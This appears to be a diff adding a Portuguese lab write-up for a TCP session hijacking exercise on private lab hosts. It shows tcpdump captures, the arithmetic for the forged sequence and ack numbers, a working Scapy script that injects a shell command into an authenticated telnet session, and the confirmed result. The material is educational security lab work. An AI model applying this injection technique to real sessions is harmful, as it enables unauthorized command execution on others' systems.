@@ -1,0 +1,54 @@
+========================================
+TASK 3 - TCP Session Hijacking
+========================================
+
+OBJETIVO: injetar comando malicioso em sessao telnet autenticada
+entre user1 (10.9.0.6) e victim (10.9.0.5).
+
+PASSO 1 - Sessao autenticada estabelecida:
+  [user1]# telnet 10.9.0.5  (login: seed / senha: dees)
+  tcp  0  0  10.9.0.5:23  10.9.0.6:46674  ESTABLISHED
+
+PASSO 2 - Captura tcpdump no attacker:
+  Pacote SYN user1:
+    IP 10.9.0.6.46674 > 10.9.0.5.23: Flags [S], seq 1661245704
+
+  Pacote SYN-ACK victim:
+    IP 10.9.0.5.23 > 10.9.0.6.46674: Flags [S.], seq 854500573, ack 1661245705
+
+  Estado pos-login (ultimos pacotes):
+    IP 10.9.0.5.23 > 10.9.0.6.46674: Flags [P.], seq 607:651, ack 76
+    IP 10.9.0.6.46674 > 10.9.0.5.23: Flags [.], ack 651
+
+  Calculo dos valores de injecao:
+    inject_seq = user1_ISN + seq_relativo = 1661245704 + 76 = 1661245780
+    inject_ack = victim_ISN + seq_rel_victim = 854500573 + 651 = 854501224
+
+PASSO 3 - Script Scapy (skeleton do PDF preenchido):
+  #!/usr/bin/env python3
+  from scapy.all import *
+
+  ip   = IP(src="10.9.0.6", dst="10.9.0.5")
+  tcp  = TCP(sport=46674, dport=23, flags="PA", seq=1661245780, ack=854501224)
+  data = "touch /tmp/HIJACKED\r\n"
+  pkt  = ip/tcp/data
+  ls(pkt)
+  send(pkt, verbose=0)
+
+PASSO 4 - Execucao no attacker:
+  [attacker]# python3 /volumes/hijack.py
+  (ls(pkt) mostra campos IP, TCP e payload)
+  Comando injetado na sessao telnet!
+
+RESULTADO:
+  ANTES:  ls /tmp/HIJACKED -> NAO existe
+  DEPOIS: -rw-rw-r-- 1 seed seed 0 Jul 31 20:05 /tmp/HIJACKED
+  [+] HIJACK FUNCIONOU!
+
+EXPLICACAO:
+  O attacker forja um pacote TCP com flags PSH+ACK, usando o IP e
+  porta de user1 como origem. O victim recebe o pacote como se
+  fosse user1 digitando um comando no terminal telnet. Como o seq
+  e ack estao corretos, o victim aceita o pacote e o shell executa
+  o comando injetado. A sessao real de user1 fica dessincronizada
+  (o kernel de user1 enviara RSTs), mas o comando ja foi executado.
